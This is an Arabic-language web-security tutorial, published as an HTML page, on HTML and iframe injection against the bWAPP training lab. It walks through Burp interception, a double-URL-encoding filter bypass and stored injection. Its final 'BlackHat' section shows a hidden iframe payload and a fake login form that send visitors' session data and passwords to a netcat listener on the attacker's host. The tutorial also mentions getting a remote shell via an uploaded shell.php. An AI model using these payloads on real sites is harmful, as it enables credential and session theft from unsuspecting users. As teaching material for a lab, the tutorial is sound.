@@ -1,0 +1,635 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>OWASP Top 10: injection, part 1 · Ahmed Attia</title>
+<link rel="stylesheet" href="../../style.css">
+</head>
+<body>
+
+<header lang="en">
+  <h1>OWASP Top 10: injection, part 1</h1>
+  <p>by Ahmed Attia (MrLimbo) · August 2019</p>
+</header>
+
+<main class="article" dir="rtl">
+<p><br/>
+المحتوى : </p>
+<br/>
+1- Burp&amp;Proxy<br/>
+<br/>
+2- HTTP Protocol .<br/>
+<br/>
+3- HTTP Request &amp; Response Message .<br/>
+<br/>
+4- HTML Injection - Reflected (GET) low &amp; medium .<br/>
+<br/>
+5- HTML Injection - Reflected (POST)  low &amp; medium .<br/>
+<br/>
+6- HTML Injection - Reflected (Current URL) low .<br/>
+<br/>
+8- HTML Injection - Stored (Blog) low .<br/>
+<br/>
+9- iFrame Injection low .<br/>
+<br/>
+9- Use  HTML injection as a BlackHat Hacker .<br/>
+<br/>
+<p>سوف نكمل الجزء الخاص بالـ Html Injection  في هذا الموضوع لكن سوف نحتاج الى قدر من التدريب على كل حالة بالتفصيل في هذه السلسلة ،  لذا يجب عليك عمل مختبر صغير لكي تقوم بالتدرب فيه ،  بعد العديد من عمليات البحث وجدت أفضل خيار سوف يساعدنا في عملية التدريب هذه وهو "<a href="http://www.vulnerablewebapps.org/">vulnerablewebapps</a>"  . <br/>
+حسنا هو باختصار عبارة عن نظام تشغيل وهمي يحتوي على أشهر منصات الـ Vulnerable Web Application  . </p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>VMWare Ubuntu 18.04 server appliance .
+
+user:va
+PASS: vulnerablewebapps</code></pre>
+
+<p>كل ما عليك فقط هو تشغيلها والدخول عليها من متصفح ثم بدأ العمل أو بإمكانك تحميل المنصة التي تريدها وتشغيلها على نظام التشغيل الخاص بك . . <br/>
+<br/>
+سوف نبدأ مع نبذة لأشهر أداة في مجال أمن تطبيقات الويب .</p>
+<br/>
+<b> Burp Suite</b><br/>
+
+
+
+<img alt="Screenshot 1" loading="lazy" src="img-01.jpg"/>
+
+<br/>
+​<p>الـ  Burp Suite أو الـ Burp  هى أداة لإختبار أمان تطبيق الويب. تمت كتابة الأداة بلغة الـ Java وتطويرها بواسطة PortSwigger Web Security .<br/>
+<br/>
+تحتوي الأداة على ثلاثة إصدارات. إصدار الـ Community  يمكن تنزيله مجانًا وإصدار احترافي وإصدار Enterprise يمكن شراؤه بعد فترة تجريبية .<br/>
+<br/>
+يوجد في الأداة عن ما يقارب ٩ أدوات مثل : </p>
+<br/>
+proxy server, scanner and intruder also spider, a repeater, a decoder, a comparer, an extender and a sequencer . <br/>
+<p> لكن أهم أداة فيها هو الـ HTTP Proxy  . وهذا ما سوف نستخدمه حاليا . <br/>
+ووظيفته أن يكون في المنتصف بينك وبين الموقع لتعديل الطلبات التي ترسلها إلى الموقع . يمكنك تحميل الأداة من الموقع الرسمي الخاص بها  .  <a href="https://portswigger.net/burp">portswigger .</a><br/>
+<br/>
+وسوف تحتاج إلى متصفح مثل FireFox مع إضافة <a href="https://addons.mozilla.org/en-US/firefox/addon/foxyproxy-standard/?src=search">FoxyProxy .</a><br/>
+ لـ تفعيل الـ Proxy وقت الحاجة مع الـ Burp . <br/>
+</p>
+<br/>
+
+
+
+<img alt="Screenshot 2" loading="lazy" src="img-02.png"/>
+
+​<p><br/>
+في البداية تعالوا نفهم بعض الأساسيات في الجزء الخاص بالـ WEB . <br/>
+ما هو الـ  HTTP Protocol  :<br/>
+<br/>
+هو في البداية أكثر بروتوكول مستخدم للإنترنت في العالم . وهو يقوم بإدارة عمليات الاتصالات بين الحاسوب و الـ Web Server ويتم ذلك عن طريق الـ HTTP Requests and receiving HTTP Responses .<br/>
+<br/>
+هناك ثلاثة أشياء رئيسيه  يجب عليك معرفتهااولا  عن الـ HTTP :   </p>
+<br/>
+<br/>
+1- Connectionless Protocol:<br/>
+<p>أي أنه بعد أن يقوم الحاسوب بعمل طلب Request الى الـServer  يتم فصل الاتصال بينهماحتي يقوم الـ Server بعمل Respond  او الرد علية مرة أخرى . <br/>
+</p>
+<br/>
+2-The HTTP can deliver any sort of data .<br/>
+<p>يستطيع HTTP protocol  أن يقوم بتوصيل أي نوع من البيانات طالما أن الطرفين يستطيعون قراءتها وتبادلها .</p>
+<br/>
+<br/>
+3- The HTTP protocol is a stateless .<br/>
+<p> عندما يقوم الحاسوب بالاتصال بالسيرفر يكون كلاهما على معرفة ببعضهما في الاتصال الحالي فقط ، عندما يتم فصل الاتصال وإعادته مرة أخرى يجب عليهما تعريف بعضهما البعض مرة أخرى ولذلك تم إيجاد ما يعرف بالـ Cookies . لإبقاء حالات الاتصال حتى أثناء التنقل بين الصفحات .<br/>
+<br/>
+والان كيف تعمل عمليات  الإتصال تلك بواسطة  الـ HTTP :<br/>
+تتكون من جزئين أساسيين الأول وهو الطلب Request والثاني هو الرد Response . </p>
+<br/>
+<u>Request-Response Cycle</u><br/>
+<br/>
+
+
+
+<img alt="Screenshot 3" loading="lazy" src="img-03.png"/>
+
+​<p><br/>
+عندما تود بدا إتصال مع السيرفر يرسل في البداية المستخدم Http Request Message .<br/>
+ثم يتلقى الخادم الطلب يقوم بمعالجتة ثم يرسل الرد مرة أخرى للمستخدم HTTP Response Message .</p>
+<br/>
+<b>1- </b><b>HTTP Request Message : </b>​<br/>
+<p>حسنا مما تتكون الـ Request Message   .<br/>
+هو في الغالب يكون الطلب الذي يقوم به المستخدم للسيرفر ويتكون من :</p>
+<br/>
+
+
+<img alt="Screenshot 4" loading="lazy" src="img-04.png"/>
+<br/>
+<ul>
+<li>Method </li>
+</ul><p>هي ببساطة تشبه الأمر  الذي يعطيه المستخدم للسيرفر ، مثلا اجلب الصفحة كذا او حتى امسح كذاا .. الخ . وها هي أشهر الأنواع التي سوف نقابلها<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 5" loading="lazy" src="img-05.png"/>
+
+<br/>​<p>سوف نفهم آلية عمل كل منهم ، لكن في موضوع الـ  HTML Injection سوف نقوم بالتركيز على GET and POST  وهما السبب من البداية في شرحنا لهذا الجزء تحديدا . .<br/>
+</p>
+<br/>
+<b>GET</b>​<p><br/>
+باختصار هي تستخدم مع الـURLs هدفها الأساسي هو جلب صفحة التي يريدها المستخدم مثال :</p>
+<br/>
+
+
+
+<pre dir="ltr"><code>GET /index.php HTTP/1.1
+
+Host: www.nakerah.net</code></pre>
+
+<br/>
+<b>POST</b><br/>​<p>باختصار هي تستخدم أكثر مع مدخلات المستخدم التي يرسل الى السيرفر .</p>
+<br/>
+
+
+
+<pre dir="ltr"><code>POST /index.php?login/login HTTP/1.1
+
+Host: www.nakerah.net
+
+login=admin&amp;register=0&amp;password=admin</code></pre>
+
+<p>على سبيل المثال هنا عندما فتحت صفحة Nakerah.net  قمت فقط بالتسجيل باسم مستخدم  وأيضا كلمة مرور admin . وكان هذا هو شكل الطلب عند اعتراضه .<br/>
+<br/>
+حسنا كيف لي ان احصل على هذا الشكل .  ومعرفة الطلب إذا كان GET or POST etc.. عن طريق شيء ما يكون في المنتصف بين المتصفح وبين الموقع مثل Proxy وفي حالتي استخدمت Burp Suite .<br/>
+</p>
+<br/>
+<ul>
+<li><b>URL</b><br/>
+<p>يحتوي علي الرابط التي سوف تطبق علية هذه الـ Method .</p>
+</li>
+<li><b>HTTP Version .</b></li>
+</ul><p>أصدار الـ HTTP اشهر نوعان هما HTTP/1.0 and HTTP/1.1 الفرق بينهما فقط أحدهم يفصل الاتصال بعد كل طلب والاصدار الحديث يبقي الاتصال وهو الـ  HTTP/1.1 .</p>
+<br/><br/><b>2- HTTP Response Message :</b>​<p>يكون هو الرد الذي يأتي به السيرفر اليك .<br/>
+
+
+<img alt="Screenshot 6" loading="lazy" src="img-06.png"/>
+
+<br/>
+<br/>
+أكثر ما يهمنا هنا هو الـ Status code  وانواعه هي :<br/>
+
+
+<img alt="Screenshot 7" loading="lazy" src="img-07.png"/>
+
+<br/><br/>حسنا لنتوقف قليلا ولنرى ما الهدف من هذا كله في الـHTML Injection . <br/>
+سابقا طلبت منك بيئة للعمل عليها والتدريب عليها وقمت بإختيارvulnerablewebapps وسوف نبدأ بمنصة الـ bwapp . <br/>
+</p>
+<br/>
+<i><u>يمكنك تحميل كل ما تريدة من كل هذه الـ Web servers من المواقع الخاصة بها .</u></i>​<br/>
+<p>بعد الدخول على المنصة نجد هنا الثغرات التي قمنا بتعريفها مسبقا التي تندرج تحت الـA1 "اشهر المخاطر الأمنية " .<br/>
+<br/>
+وبعد فهمنا للـ GET &amp; POST  وكيفية عملهم هيا نجرب التعامل معهم علي مستوي متقدم . </p>
+<br/>
+
+
+<img alt="Screenshot 8" loading="lazy" src="img-08.png"/>
+
+<br/>
+<br/>
+<u><b>HTML Injection - Reflected (GET) low</b></u><br/>​<p>بعد اختيار HTML injection – Reflected GET و اختيار مستوى الصعوبة منخفض " Low " .<br/>
+سوف نجد خانتين لإدخال الـ First name and Last name هيا لنرى كيف نتعامل معه . <br/>
+لنجرب الفحص اليدوي :</p>
+<br/>
+
+
+
+<img alt="Screenshot 9" loading="lazy" src="img-09.png"/>
+
+​<p>عند ادخال الاسم الاول والاخير يتم طباعتهم كما هما ، هيا نري علي مستوي الـ Burp.<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 10" loading="lazy" src="img-10.png"/>
+
+<br/>​
+
+
+
+<pre dir="ltr"><code>GET /bWAPP/htmli_get.php?firstname=nakerah&amp;lastname=network&amp;form=submit HTTP/1.1</code></pre>
+
+<p>لنقم بتجربة تغير قيمة المتغير أو الاسم قبل ارساله للموقع .</p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>GET /bWAPP/htmli_get.php?firstname=&lt;h1&gt;nakerah&lt;/h1&gt;&amp;lastname=network&amp;form=submit HTTP/1.1</code></pre>
+
+
+
+<img alt="Screenshot 11" loading="lazy" src="img-11.png"/>
+
+<br/>​<br/>
+
+
+<img alt="Screenshot 12" loading="lazy" src="img-12.png"/>
+
+<br/>​<p>ها هو أثر التطبيق تم بنجاح ولكن كل هذا في ظل عدم وجود أي عقبات أمامنا . هيا نقوم بزيادة الصعوبة قليلا . ونفهم الآلية وراء عملها .  لكن قبل ذلك تذكر الطرق التي ذكرناها سابقا فيما يخص باكتشاف الثغرات   إما عن طريق الاختبار اليدوي الخاص بك ، او عن طريق احدى برامج فحص الثغرات ، او عن طريق فحص الكود المصدري اذا وجد .<br/>
+<br/>
+فحص الكود:<br/>
+<br/>
+سوف تجد كود هذا التحدي في في مسار</p>
+<br/>
+
+
+
+<pre dir="ltr"><code>bWAPP/ htmli_get.php</code></pre>
+
+
+
+<img alt="Screenshot 13" loading="lazy" src="img-13.png"/>
+
+<br/>​<p>نرى أنه في المستوي 0  لا يوجد أي نظام تحقق من المدخلات . لذلك لم نواجه أي مشاكل .<br/>
+---------------------------------------------------------------------------------------------------------------------------------​</p>
+<br/>
+<u><b>HTML Injection - Reflected (GET) Medium</b></u>​<p>دعونا نرى ما الذي يحدث عند زيادة الصعوبة إلى المستوى المتوسط .</p>
+<br/>
+
+
+<img alt="Screenshot 14" loading="lazy" src="img-14.png"/>
+
+<br/>​<p>عند تكرار نفس الخطوات السابقة تماما لكن مع تعديل المستوى الى medium . <br/>
+نرى أنه تم طباعة الـ Tags كما هي !! لكن أين المشكلة .<br/>
+بالضغط زر الماوس الأيمن على view-source لنقوم بفحص كود الصفحة . <br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 15" loading="lazy" src="img-15.png"/>
+
+<br/>​<p>نرى أنه قد تحول الـPayload من . </p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>Welcome &lt;h1&gt;nakerah2&lt;/h1&gt; network2</code></pre>
+
+<p>الى .</p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>Welcome &amp;lt;h1&amp;gt;nakerah2&amp;lt;/h1&amp;gt; network2</code></pre>
+
+<p>الفرق بين الاثنين هنا هو أن الـ &lt;&gt; تم عمل لهم Encode أو ترميز . لذا دعونا نرى كيف يمكننا تخطي هذا الـ Filter .<br/>
+<br/>
+لذا دعونا نقم بعمل URL  Encode للـ Payload وذلك إما عن طريق Burp or Online .<br/>
+</p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+
+
+
+
+
+<pre dir="ltr"><code>URL Encoding
+%3c%68%31%3e%6e%61%6b%65%72%61%68%32%3c%2f%68%31%3e</code></pre>
+
+
+
+
+
+<pre dir="ltr"><code>URL Encoding*2
+%25%33%63%25%36%38%25%33%31%25%33%65%25%36%65%25%36%31%25%36%62%25%36%35%25%37%32%25%36%31%25%36%38%25%33%32%25%33%63%25%32%66%25%36%38%25%33%31%25%33%65</code></pre>
+
+<p><br/>
+بعد عمل Encode as URL للـ Payload  وقمنا بتغيير الـ Request اصبح بهذا الشكل </p>
+<br/>
+
+
+<img alt="Screenshot 16" loading="lazy" src="img-16.png"/>
+
+<br/>​<p>لكن ، لم يتغير أي شيء ..<br/>
+لكن لاحظوا انه قام بعمل Decode للـ Payload وأظهره على شكله الأصلي. وهذا يدل ان الـFilter يقوم بعمل Decode للمدخلات . </p>
+<br/>
+
+
+<img alt="Screenshot 17" loading="lazy" src="img-17.png"/>
+
+<br/>​<p>حسنا لنقم بتجربة عمل  Encode *2 للـ Payload بحيث انه اذا قام بعمل Decode  مره سوف يجد الأخرى أيضا ليس بها أي من علامات الـ &lt;&gt; التي يبحث عنها .<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 18" loading="lazy" src="img-18.png"/>
+
+<br/>​<p>تم بالفعل تطبيق التغيير على الصفحة وتم تخطي الـ Filter . <br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 19" loading="lazy" src="img-19.png"/>
+
+<br/>​<p>الآن لنقم بمراجعة الكود المصدري لنتأكد من هذا ، في نفس المسار السابق شرحه في حالة الـ low  لكن هذه المرة في وجود Filter .<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 20" loading="lazy" src="img-20.png"/>
+
+<br/>​<p>نجد أنه في حالة الـ Medium  يقوم باستخدامFilter معين  ، لكن هذه المرة دعونا نتفقد كيف يعمل هذا الـ Filter  أو الدالة التي تقوم بعملEncode  ،و نجدها  في الملف الذي يسمي  </p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>functions_external.php</code></pre>
+
+<p>ها هو الـ فلتر. <br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 21" loading="lazy" src="img-21.png"/>
+
+<br/>​<p>نجد أنه فعلا يقوم بعمل تغيير  لعلامات الـ &lt;&gt;  الى ما هو موضح امامنا . ولان هذا محتوي تعليمي سوف نجد ان طريقة إجتياز هذا الإختبار مذكورة في الأسفل كـ تعليق ، بانه يجب عمل Encoding مرتين للـ Payload  وهذا ما اكتشفناه سويا . <br/>
+أما الآن دعونا ننتقل إلى مرحلة متقدمة قليلا . تذكر ان كل هذه التغيرات التي نقوم بإرسالها تستخدم الـ GET اي يمكن حقنها او ادخالها  مباشرة داخل الـ URL . </p>
+<br/>
+<u><b>HTML Injection - Reflected (POST) low</b></u>​<p>أما بالنسبة للجزء الخاص بالـ POST  عند ضبط المنصة على POST and low  ونقوم بإدخال المدخلات في أماكنها نجد انه قد تغير الـ الRequest الي POST عوضا عن GET الفرق الوحيد بينهما انه في الـ GET كان المتغير يتم وضعه في الرابط URL  ويرسل الى الطلب إلى الموقع .<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 22" loading="lazy" src="img-22.png"/>
+
+<br/>​<p>قمت بتغييرها الى الـ Payload . </p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>&lt;h1&gt;nakerah2&lt;/h1&gt;</code></pre>
+
+<p>وكالعادة تم التطبيق </p>
+<br/>
+
+
+<img alt="Screenshot 23" loading="lazy" src="img-23.png"/>
+
+<br/>​<p>حسنا لنرى في حالة الـ Medium . <br/>
+</p>
+<br/>
+
+
+
+<img alt="Screenshot 24" loading="lazy" src="img-24.png"/>
+
+<br/>​<p>قمت بوضع نفس الـ Payload وهو في حالة الـ URL*2 Encoded . <br/>
+</p>
+<br/>
+
+
+
+<img alt="Screenshot 25" loading="lazy" src="img-25.png"/>
+
+<br/>​<p>وأيضا تم التطبيق بنجاح ... الفكرة هي نفسها و كلها تكمن في كيفية تخطي الـFilter .<br/>
+</p>
+<br/>
+<u><b>HTML Injection - Reflected (URL)</b></u>​<p>في هذه الحالة لا يوجد لدينا اماكن إدخال محددة أو واضحة . إذا لنقم بتجربة التعديل قليلا في مكان الإدخال الوحيد لدينا وهو الـ URL . <br/>
+في هذه الحالة لا يوجد مكان لإدخال لكن إذا لاحظنا أنه كان هناك نوعا ما من دالة تقوم بطباعة الرابط الحالي في الصفحة .<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 26" loading="lazy" src="img-26.png"/>
+
+<br/>​<p>سوف اجرب اضافة كلمات الى الرابط لأرى التغيير وبناء عليه سوف نقرر كيف نتعامل معه . <br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 27" loading="lazy" src="img-27.png"/>
+
+<br/>​
+
+
+
+<pre dir="ltr"><code>http://192.168.1.12/bWAPP/htmli_current_url.php
+http://192.168.1.12/bWAPP/htmli_current_url.php/Limbo</code></pre>
+
+<br/>
+
+
+<img alt="Screenshot 28" loading="lazy" src="img-28.png"/>
+
+<br/>​<p>تمت طباعة الكلمة بنجاح الآن لنرى هل يمكننا عمل inject for Payload .<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 29" loading="lazy" src="img-29.png"/>
+
+<br/>​<p>ثم …</p>
+<br/><br/><img alt="Screenshot 30" loading="lazy" src="img-30.png"/>
+<p><br/>
+تمت ،  و  الملاحظة من هذه الطريقة هو دائما تفحص الطلب والرد من الموقع واليه ، دائما قم بعملية الفحص كي تفهم جيدا آلية عمل الصفحة .<br/>
+</p>
+<br/>
+<u><b>HTML Injection - Stored (Blog)</b></u>​<p>هو اخطر نوع في جميع الأنواع السابقة ، السبب هو أنه لا حاجة في ارسال الـPayload   للضحية . يكون عبارة عن Stored  أي يتم تخزينه على السيرفر نفسة مثل Comment  أي عند دخول أي شخص على هذه الصفحة سوف يتم تطبيق الـ Payload تلقائيا .<br/>
+عند وضع النص والضغط على Submit  يتم تسجيلها في الـ DATA Base لهذه الصفحة . هيا نحاول اعتراض الطلب ونقوم بالتعديل علية .<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 31" loading="lazy" src="img-31.png"/>
+
+<br/>​<p>في البداية مثل كل مرة تم تسجيل النص بدون اي مشكلة .  لنحاول اعتراض الـ Request  ثم  إدخال بعض الـ Tags. </p>
+<br/>
+
+
+<img alt="Screenshot 32" loading="lazy" src="img-32.png"/>
+
+<br/>​<p>نلاحظ أنه في المتغير entry يوجد قيمة التي قمنا بإدخالها في الـ Text box . وأيضا هذا طلب للسيرفر من النوع POST  وقد اتفقنا مسبقا انه بهذة الطريقة وليس عن طريق طلب صفحة من الموقع مثل GET . <br/>
+<br/>
+بعد وضع الـ Payload "داخل المتغير entry  في الصف الاخير "<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 33" loading="lazy" src="img-33.png"/>
+<p><br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 34" loading="lazy" src="img-34.png"/>
+
+<br/>​<p>تم تخزين الـ Payload  بنجاح في الصفحة . والتأثير سوف يطبق علي اي شخص يقوم بالدخول وليس عليك ارسال الـ Payload له .<br/>
+النوع الأخير اليوم وهو</p>
+<br/>
+<b>iFrame Injection</b>​<p>ما هو اصلا الـ Iframe . <br/>
+هو أحد الـ  HTML &lt;iframe&gt; Tag في عملة يقوم بعرض ملف معين من علي السيرفر يكون و على هذا الشكل .</p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>&lt;iframe src="demo_iframe.htm" height="200" width="300"&gt;&lt;/iframe&gt;</code></pre>
+
+<p>يتكون من مسار الملف وحجم عرضه على الشاشة  .في حالتنا هذه هو الرابط . </p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250</code></pre>
+
+<br/>
+
+
+<img alt="Screenshot 35" loading="lazy" src="img-35.png"/>
+
+<br/>​<p>نلاحظ أن هناك متغير باسم ParmUrl يقوم بعرض في المسار الحالي ملف  robot.txt وهذه هي أبعاد ٢٥٠×٢٥٠ .<br/>
+<br/>
+حسنا ما يدور ببالك الآن انه يمكنك تشغيل أو فتح أي ملف علي السيرفر اذا غيرنا المسار .. حسنا هذا تخمين جيد جدا ، لكن كيف سوف تعرف أسماء ومسارات الملفات على السيرفر ؟ هنا يأتي دور الـfuzzers أشهر الأنواع استخداما هوdirbuster . <br/>
+قد قمت بتوفير الوقت ورفع صورة علي السيرفر بنفسي لنقوم بعرضها لنرى ..</p>
+<br/>
+
+
+<img alt="Screenshot 36" loading="lazy" src="img-36.png"/>
+
+<br/>​<p>تم العرض ، يمكنك أيضا رفع ملف مثل  shell.php    على السيرفر وعند فتح الملف يعطيك امكانية عمل Remote Code Exec  و التحكم في  السيرفر  . يمكنك عمل اتصال بسيط بواسطة الـ Netcat   لتحصل علي Shell access  للـ حاسوب الخاص بك وتطبيق الأوامر مباشرة ايضا علي السيرفر من حاسوبك .<br/>
+لكن لم نتطرق الى هذا بعد كل ما يهمنا الآن كيف نقوم تطبيق Html injection .<br/>
+يمكنك محاولة استخدام HTML  injection  العادية بدون رفع أي ملفات علي السيرفر تعالوا لنرى كيف . عند عمل فحص كود المصدر للصفحة نجده هكذا . <br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 37" loading="lazy" src="img-37.png"/>
+
+<br/>​<p>وهذا هو الرابط الأساسي</p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250</code></pre>
+
+<p>ماذا يحدث اذا جربنا وضع مدخلات داخل الطلب GET أي عن طريق الرابط مثل . </p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>http://192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250nakerah</code></pre>
+
+<p>لم يطبع شيء على الشاشة بعد لكن دعونا نرى ماذا يحدث في الخلفية<br/>
+</p>
+<br/>
+
+
+<img alt="Screenshot 38" loading="lazy" src="img-38.png"/>
+<p><br/>
+هممم كما ترون لن نستطيع طباعة الكلمة مادام كود الصفحة ليس بالشكل الصحيح للـ HTMLلذا دعونا نرى ما يممكننا فعله هنا " دائما الحل يكمن في جعل كود الصفحة الـ HTML سليم . <br/>
+لذا سوف أقوم بغلق الـ Iframe  الاولي ووضع بداية للـ Iframe الاخيره واكتب الـ Payload   الخاص بي في المنتصف . <br/>
+</p>
+<br/>
+
+
+
+
+<pre dir="ltr"><code>192.168.1.11/bWAPP/iframei.php?ParamUrl=robots.txt&amp;ParamWidth=250&amp;ParamHeight=250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;</code></pre>
+
+
+
+
+
+<pre dir="ltr"><code>&lt;/div&gt;
+
+&lt;div id="main"&gt;
+
+    &lt;h1&gt;iFrame Injection&lt;/h1&gt;
+
+    &lt;iframe frameborder="0" src="robots.txt" height="250"&gt;&lt;/iframe&gt;&lt;h1&gt;nakerah&lt;/h1&gt;&lt;iframe&gt;" width="250"&gt;&lt;/iframe&gt;
+
+&lt;/div&gt;</code></pre>
+
+<br/>
+
+
+<img alt="Screenshot 39" loading="lazy" src="img-39.png"/>
+
+<br/>​<p>تمت هذة ايضا :)</p>
+<br/>
+<u><b>Use  HTML injection like BlackHat Hacker</b></u>​<p>لنرى بعض التأثير السلبي لـ HTMl Injection as a black hat hacker . <br/>
+هذا مثال علي اكثر نوع ضرر وهو الـ Stored . <br/>
+
+
+<img alt="image20.png" loading="lazy" src="img-40.png"/>
+<br/>
+قمت بفتح Netcat "nc"   وجعله في وضع انتظار الاتصال على المنفذ ١٢٣٤ .<br/>
+ليقوم بتلقي أي شيء يأتي له علي هذا المنفذ للعلم ان عنوان الـ Kali هو 192.168.1.8 .<br/>
+<br/>
+
+
+<img alt="image361111.png" loading="lazy" src="img-41.png"/>
+ </p>
+<br/>
+
+
+
+<pre dir="ltr"><code>&lt;iframe src="http://192.168.1.8:1234/shell.html" height="0" width="0"&gt;&lt;/iframe&gt;</code></pre>
+
+<p>ثم ها هو الـ Payload .<br/>
+الان لنرى النتيجة . </p>
+<br/>
+
+
+<img alt="mm.png" loading="lazy" src="img-42.png"/>
+<p><p>:) الان كما ترون تم ارسال جميع  معلومات الـ Session  الى الـ NetCat .<br/>
+تم الحصول ايضا على معلومات الـ User Agent ومعلومات مهمه اخرى ، وأي شخص سوف يقوم بزيارة الموقع سوف تحصل على بياناته . هيا لنقم بتجربة شيء أفضل ـ سوف أقوم بفتح إتصال مرة اخرى بنفس الطريقة السابقة ثم ..<br/>
+</p>
+<br/><br/><img alt="ha.png" loading="lazy" src="img-43.png"/>
+<br/>
+قمت بتعديل على الصفحة وإدخال بعض خانات إدخال البيانات مثل اسم المستخدم وكلمة المرور .​</p>
+<br/>
+
+
+
+<pre dir="ltr"><code>&lt;form name="login" action="http://192.168.1.8:1234/shell.html"&gt;
+&lt;div&gt;
+    &lt;label for="username"&gt;Username:&lt;/label&gt;
+    &lt;input type="text" id="username" name="username"&gt;
+&lt;/div&gt;
+&lt;div&gt;
+    &lt;label for="pass"&gt;Password &lt;/label&gt;
+    &lt;input type="password" id="pass" name="password" &gt;
+&lt;/div&gt;
+&lt;input type="submit" value="Sign in"&gt;
+&lt;/form&gt;</code></pre>
+
+
+
+<img alt="nc.png" loading="lazy" src="img-44.png"/>
+<br/>
+<p>كما ترى قد تم إرسال الية البيانات كاملة .☺ وهذا السبب انه بعض الثغرات في المواقع يتم دفع مقابلها مال والمواقع الأخرى يدفع مقابلها أضعاف ولنفس الثغرة .<br/>
+<br/>
+إذا وجدت مثل هذه الثغرة في بنك " أي بإمكانك استعارة :3   بيانات المستخدم لكن الخطورة أنه  يملك أموال  . وفي موقع آخر ليس لدية نفس الخطورة  يمكنك عمل نفس التأثير لكن الاختلاف انه ليس موقع لتداول بيانات حساسة مثل البنوك على سبيل المثال .<br/>
+
+
+<img alt="hackerone.png" loading="lazy" src="img-45.png"/>
+<br/>
+يتم دفع ما يقارب 20  ألف دولار من أجل  ثغرات الـ XSS في البنوك مثل الـ PayPal لكن هذا لا يمنع من انها من الممكن ان تحصل بها على معلومات مدير الموقع الخ..<br/>
+<br/>
+الـ XSS سوف نتكلم عنها قريبا ان شاء الله ، تتبع نفس الطريقة تماما التي شرحناها في لكن عوضا عن حقن HTML سوف نعمل على Java Script .<br/>
+</p>
+</main>
+
+<footer lang="en">
+  <a href="../../">HOME</a> • <a href="../../#articles">ARTICLES</a> • <a href="https://nakerah.net/community/resources/01-owasp_top10-injection-part-1.266/">ORIGINAL ON NAKERAH</a>
+</footer>
+
+</body>
+</html>
